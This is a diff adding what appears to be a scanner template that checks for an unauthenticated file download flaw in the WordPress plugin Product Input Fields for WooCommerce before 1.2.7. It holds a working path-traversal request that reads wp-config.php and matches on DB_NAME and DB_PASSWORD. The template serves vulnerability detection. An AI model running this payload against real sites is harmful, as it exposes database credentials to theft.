@@ -1,0 +1,29 @@
+id: wp-woocommerce-file-download
+info:
+  name: Product Input Fields for WooCommerce < 1.2.7 - Unauthenticated File Download
+  severity: high
+  tags:
+  - wordpress
+  - woocommerce
+  - lfi
+  - wp-plugin
+  - wp
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-admin/admin-post.php?alg_wc_pif_download_file=../../../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
